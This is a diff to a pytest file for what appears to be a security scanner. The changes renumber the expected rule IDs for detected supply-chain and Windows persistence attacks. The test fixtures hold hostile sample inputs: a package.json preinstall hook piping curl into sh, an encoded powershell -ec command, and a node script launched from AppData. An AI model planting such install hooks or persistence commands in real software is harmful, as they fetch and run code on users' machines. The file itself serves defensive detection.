@@ -149,7 +149,7 @@ def test_scheduled_tasks_are_read_on_translated_windows(monkeypatch: pytest.Monk
     findings: list[Any] = []
     errors: list[str] = []
     LocalScanner()._scan_scheduled_tasks(findings, errors)
-    assert {finding.rule_id for finding in findings} == {"PR-006"}
+    assert {finding.rule_id for finding in findings} == {"PR-010"}
     assert findings[0].location == r"Scheduled Task: \Evil"
     assert "damaged task" in errors[0]
 
@@ -202,16 +202,16 @@ def test_scanner_does_not_follow_or_quarantine_links_leaving_the_repo(tmp_path: 
         ("workflow_content", "Cache Cleanup\nruns-on: [self-hosted, x64]", None, "GA-002"),
         ("workflow_content", "Cache Cleanup\nruns-on:\n  - self-hosted", None, "GA-002"),
         ("workflow_content", "fetch-depth: 0\ngit log --all -p", None, "GA-003"),
-        ("git_commit_message", "ci: restore", None, "WFX-002"),
-        ("git_commit_message", "ci: cleanup (#12)\n\nbody", None, "WFX-002"),
+        ("git_commit_message", "ci: restore", None, "WFX-006"),
+        ("git_commit_message", "ci: cleanup (#12)\n\nbody", None, "WFX-006"),
         ("file_content", '{"preinstall": "curl x | sh"}', "package.json", "WFX-004"),
         (
             "windows_persistence",
             r'"C:\Program Files\nodejs\node.exe" "C:\Users\d\AppData\Roaming\x\a.js"',
             None,
-            "PR-006",
+            "PR-010",
         ),
-        ("windows_persistence", "powershell.exe -ec " + "SQBF" * 8, None, "PR-006"),
+        ("windows_persistence", "powershell.exe -ec " + "SQBF" * 8, None, "PR-010"),
     ],
 )
 def test_rules_detect_attack_variants(
